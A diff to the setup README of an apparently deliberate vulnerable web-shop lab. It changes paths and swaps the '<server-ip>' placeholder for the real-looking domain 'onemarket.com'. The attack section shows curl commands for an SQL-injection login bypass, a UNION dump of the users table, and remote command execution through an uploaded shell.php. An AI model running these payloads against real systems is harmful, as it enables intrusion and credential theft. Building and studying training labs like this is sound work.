@@ -12,8 +12,8 @@ on port 80 only. No port 3000 is exposed to browsers.
 
 ```
 Browser (LAN) ──:80──▶ Apache ─┬─▶ /var/www/html/onemarket/   (static HTML/CSS/JS)
-                              ├─▶ /onemarket/php/*.php        (mod_php: admin, reviews, upload)
-                              └─▶ /onemarket/api/  ──proxy──▶ 127.0.0.1:3000  (Node Express API)
+                              ├─▶ /php/*.php                 (mod_php: admin, reviews, upload)
+                              └─▶ /api/  ──proxy──▶ 127.0.0.1:3000  (Node Express API)
                                                                      │
 MySQL  (shop DB, user `onemarket`) ◀──────────────────────────────────┘
 Node API runs as a systemd service (www-data).
@@ -44,23 +44,23 @@ The script is idempotent — safe to re-run. It will:
 5. Install the systemd service `onemarket-api` and the Apache site `onemarket`, enable proxy modules.
 6. Enable ufw: allow SSH + port 80 **only from private LAN ranges**.
 
-At the end it prints the URL, e.g. `http://192.168.x.x/onemarket/`.
+At the end it prints the URL, e.g. `http://onemarket.com/` (or `http://<server-LAN-ip>/`).
 
 ## Verify
 
 ```bash
 # Node API up?
 systemctl status onemarket-api
-curl -s http://localhost/onemarket/api/products | head -c 200   # JSON product list
+curl -s http://localhost/api/products | head -c 200   # JSON product list
 
 # PHP + DB up?
-curl -s "http://localhost/onemarket/php/reviews.php?product_id=1"   # [] or reviews
+curl -s "http://localhost/php/reviews.php?product_id=1"   # [] or reviews
 
 # Frontend loads?
-curl -s -o /dev/null -w "home: %{http_code}\n" http://localhost/onemarket/index.html
+curl -s -o /dev/null -w "home: %{http_code}\n" http://localhost/index.html
 ```
 
-Then from another machine on the same LAN, open `http://<server-ip>/onemarket/` and log in
+Then from another machine on the same LAN, open `http://onemarket.com/` and log in
 with `sam / password` (or `admin / admin123`).
 
 ## Lab accounts
@@ -76,16 +76,16 @@ with `sam / password` (or `admin / admin123`).
 
 ```bash
 # SQLi login bypass (proxied through Apache now)
-curl -s -X POST http://<server-ip>/onemarket/api/login \
+curl -s -X POST http://onemarket.com/api/login \
   -H "Content-Type: application/json" \
   -d '{"username":"admin'\''#","password":"x"}'
 
 # SQLi dump users via search
-curl -s -G "http://<server-ip>/onemarket/api/search" \
+curl -s -G "http://onemarket.com/api/search" \
   --data-urlencode "q=' UNION SELECT id,username,password,email,role,address FROM users -- "
 
 # Insecure file upload -> RCE: upload shell.php via the admin upload tab, then:
-curl -s "http://<server-ip>/onemarket/uploads/shell.php?c=id"
+curl -s "http://onemarket.com/uploads/shell.php?c=id"
 ```
 
 ## Operations
